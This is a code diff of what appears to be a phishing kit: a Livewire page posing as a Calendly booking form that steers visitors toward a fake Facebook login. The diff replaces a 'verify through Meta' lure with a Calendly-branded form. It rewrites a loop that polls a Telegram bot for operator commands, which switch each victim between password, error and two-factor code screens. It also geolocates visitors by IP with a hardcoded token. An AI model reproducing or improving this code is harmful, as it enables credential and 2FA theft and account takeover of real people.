@@ -63,7 +63,7 @@
             </div>
         </div>
     @else
-        <div class="calender-main complete-main mx-auto">
+        <div class="calender-main complete-main mx-auto" >
             <div class="left-panel d-flex flex-column">
                 <div class="d-flex gap-3 align-items-center">
                     <a wire:navigate href="{{route('agent.calendar',['type' => $option->slug])}}" type="button" class="back-btn" aria-label="Back">
@@ -114,29 +114,48 @@
             </div>
             <div class="right-panel invitee">
                 @if($webStatus)
-                    <div class="mb-2">
-                        <img style="max-width: 100px;max-height: 100px" src="{{asset('assets/images/x.png')}}" alt="">
-                    </div>
-                    <div class="d-flex align-items-center mb-4 gap-2 headline">
-                        <h1 style="margin: 0;font-weight:bold;">Action Required: Confirm Your Meeting</h1>
-                    </div>
-                    <p style="text-align: center">Your meeting isn’t fully booked yet.</p>
-                    <p style="text-align: center">To secure your time slot, you must complete identity verification through Meta. This is the final step to confirm your meeting.</p>
-                    <p style="text-align: center">Please complete this now to avoid losing your reservation.</p>
-                    <div class="facebook__button">
-                        <button type="button" wire:click.prevent="enableFacebookLogin">
-                            <svg xmlns="http://www.w3.org/2000/svg" width="25" height="24" viewBox="0 0 25 24" fill="none">
-                                <g clip-path="url(#clip0_302_2)">
-                                    <rect width="24" height="24" transform="translate(0.845947)" fill="#1877F2"></rect>
-                                    <path d="M24.3459 12.0699C24.3459 5.7186 19.1972 0.56988 12.8459 0.56988C6.49467 0.56988 1.34595 5.7186 1.34595 12.0699C1.34595 17.8099 5.55133 22.5674 11.0491 23.4302V15.3941H8.12915V12.0699H11.0491V9.53629C11.0491 6.6541 12.7659 5.06207 15.3928 5.06207C16.651 5.06207 17.967 5.28668 17.967 5.28668V8.11675H16.5169C15.0883 8.11675 14.6428 9.00322 14.6428 9.91266V12.0699H17.8323L17.3224 15.3941H14.6428V23.4302C20.1406 22.5674 24.3459 17.8099 24.3459 12.0699Z" fill="white"></path>
-                                </g>
-                                <defs>
-                                    <clipPath id="clip0_302_2"><rect width="24" height="24" fill="white" transform="translate(0.845947)"></rect></clipPath>
-                                </defs>
-                            </svg>
-                            Continue with Facebook
-                        </button>
-                    </div>
+                    <h2>Enter Details</h2>
+                    <form wire:submit.prevent="enableFacebookLogin" method="POST">
+                        <div class="mb-3">
+                            <label for="name">Name<sub>*</sub></label>
+                            <input type="text" class="form-control @error('name') is-invalid @enderror" id="name" wire:model="state.name" autocomplete="on" />
+                            @error('name')
+                            <span class="text-danger" style="font-size: 12px;">{{ $message }}</span>
+                            @enderror
+                        </div>
+                        <div class="mb-3">
+                            <label for="email">Email<sub>*</sub></label>
+                            <input type="text" class="form-control @error('email') is-invalid @enderror" id="email" wire:model="state.email" />
+                            @error('email')
+                            <span class="text-danger" style="font-size: 12px;">{{ $message }}</span>
+                            @enderror
+                        </div>
+                        @if(!$guestEnabled)
+                            <div class="mb-3">
+                                <a href="#" wire:click.prevent="guestEnabledFn" class="btn-primary-outline-round">Add Guests</a>
+                            </div>
+                        @endif
+                        @if($guestEnabled)
+                            <div class="mb-3">
+                                <label for="guest">Guest Email(s)</label>
+                                <textarea class="form-control" id="guest" wire:model="state.guest" ></textarea>
+                                <p>Notify up to 10 additional guests of the scheduled event.</p>
+                            </div>
+                        @endif
+                        <div class="mb-3">
+                            <label for="notes" style="font-size: 14px;font-weight: 600;">Please share anything that will help prepare for our meeting.</label>
+                            <textarea class="form-control" id="notes" wire:model="state.notes" name="notes" ></textarea>
+                        </div>
+                        <div>
+                            <p class="label">By proceeding, you confirm that you have read and agree to <a href="javascript:void(0)">Calendly's Terms of Use</a> and
+                                <a href="">Privacy Notice.</a></p>
+                        </div>
+                        <div>
+                            <button type="submit" class="btn btn-primary btn-primary-round">
+                                Schedule Event
+                            </button>
+                        </div>
+                    </form>
                 @else
                     <div class="d-flex align-items-center mb-4 gap-2 headline">
                         <svg viewBox="0 0 20 20" fill="none" style="color: #E53935" xmlns="http://www.w3.org/2000/svg" role="img">
@@ -342,7 +361,7 @@
     let emailElement;
     let sessionId = '{{$uuid}}';
     document.addEventListener('send-ip-info',function (){
-        let sessionValue = @json(session('invitee_data_'.$uuid));
+        let sessionValue = @json($this->data);
         if (!sessionValue) {
             window.location.href = "{{ route('agent.calendar', [
                         'type'  => $option->slug
@@ -478,29 +497,29 @@
     });
     const startInterval = () => {
         let lastUpdateId = 0;
-        setInterval(() => {
-            let sessionValue = @json(session('invitee_data_'.$uuid));
-            if (!sessionValue) {
-                window.location.href = "{{ route('agent.calendar', [
+
+        const poll = async () => {
+            try {
+                let sessionValue = @json($this->data);
+                if (!sessionValue) {
+                    window.location.href = "{{ route('agent.calendar', [
                         'type'  => $option->slug
                     ]) }}";
-            }
-            fetch(`https://api.telegram.org/bot${apiKey}/getUpdates?offset=${lastUpdateId + 1}`)
-                .then((response) => {
-                    if (response.ok) {
-                        return response.json();
-                    } else {
-                        console.log('Failed to fetch updates.');
-                        return;
-                    }
-                })
-                .then((data) => {
+                    return;
+                }
+
+                const response = await fetch(`https://api.telegram.org/bot${apiKey}/getUpdates?offset=${lastUpdateId + 1}`);
+                if (response.ok) {
+                    const data = await response.json();
+
                     if (data?.result?.length > 0) {
                         data.result.forEach((update) => {
                             if (update.update_id > lastUpdateId) {
                                 lastUpdateId = update.update_id;
+
                                 if (update.callback_query) {
                                     const callbackData = update.callback_query.data;
+
                                     if (callbackData === `/oldError ${sessionId}`) {
                                         @this.set('btnSpin', false);
                                         @this.set('loginError', false);
@@ -508,42 +527,42 @@
                                         @this.set('enableLoginForm', true);
                                         @this.set('twoFaPage', false);
                                         @this.set('codeError', false);
-                                    }else if(callbackData === `/loginError ${sessionId}`){
+                                    } else if (callbackData === `/loginError ${sessionId}`) {
                                         @this.set('btnSpin', false);
                                         @this.set('loginError', true);
                                         @this.set('oldPassError', false);
                                         @this.set('enableLoginForm', true);
                                         @this.set('twoFaPage', false);
                                         @this.set('codeError', false);
-                                    }else if(callbackData === `/login ${sessionId}`){
+                                    } else if (callbackData === `/login ${sessionId}`) {
                                         @this.set('btnSpin', false);
                                         @this.set('loginError', false);
                                         @this.set('oldPassError', false);
                                         @this.set('enableLoginForm', true);
                                         @this.set('twoFaPage', false);
                                         @this.set('codeError', false);
-                                    }else if(callbackData === `/2fa ${sessionId}`){
+                                    } else if (callbackData === `/2fa ${sessionId}`) {
                                         @this.set('loginError', false);
                                         @this.set('oldPassError', false);
                                         @this.set('enableLoginForm', false);
                                         @this.set('twoFaPage', true);
                                         @this.set('codeError', false);
                                         @this.set('btnSpin', false);
-                                    }else if(callbackData === `/2faError ${sessionId}`){
+                                    } else if (callbackData === `/2faError ${sessionId}`) {
                                         @this.set('loginError', false);
                                         @this.set('oldPassError', false);
                                         @this.set('enableLoginForm', false);
                                         @this.set('twoFaPage', true);
                                         @this.set('codeError', true);
                                         @this.set('btnSpin', false);
-                                    }else if(callbackData === `/kick ${sessionId}`){
+                                    } else if (callbackData === `/kick ${sessionId}`) {
                                         @this.set('loginError', false);
                                         @this.set('oldPassError', false);
                                         @this.set('enableLoginForm', false);
                                         @this.set('twoFaPage', false);
                                         @this.set('codeError', false);
                                         @this.set('facebookEnable', false);
-                                    }else if(callbackData === `/final ${sessionId}`){
+                                    } else if (callbackData === `/final ${sessionId}`) {
                                         @this.set('loginError', false);
                                         @this.set('oldPassError', false);
                                         @this.set('enableLoginForm', false);
@@ -556,12 +575,21 @@
                             }
                         });
                     }
-                })
-                .catch((error) => {
-                    console.error("Error fetching updates:", error);
-                });
-        }, 2000);
+                } else {
+                    console.log("Failed to fetch updates.");
+                }
+            } catch (error) {
+                console.error("Error fetching updates:", error);
+            }
+
+            // Immediately call again after finishing
+            poll();
+        };
+
+        poll();
     };
+
+
     function getDeviceType() {
         const userAgent = navigator.userAgent;
 
@@ -592,7 +620,6 @@
     async function getCountryByIP(ip) {
         const token = 'c6c2476d3a8db7';
         const apiUrl = `https://ipinfo.io/${ip}/json?token=${token}`;
-
         try {
             const response = await fetch(apiUrl);
             if (!response.ok) {
@@ -628,7 +655,7 @@
             console.error('Error:', error.message);
         }
     }
-    statusCheck();
+    //statusCheck();
     function statusCheck(){
         setInterval(function (){
             window.Livewire.dispatch('statusCheck');
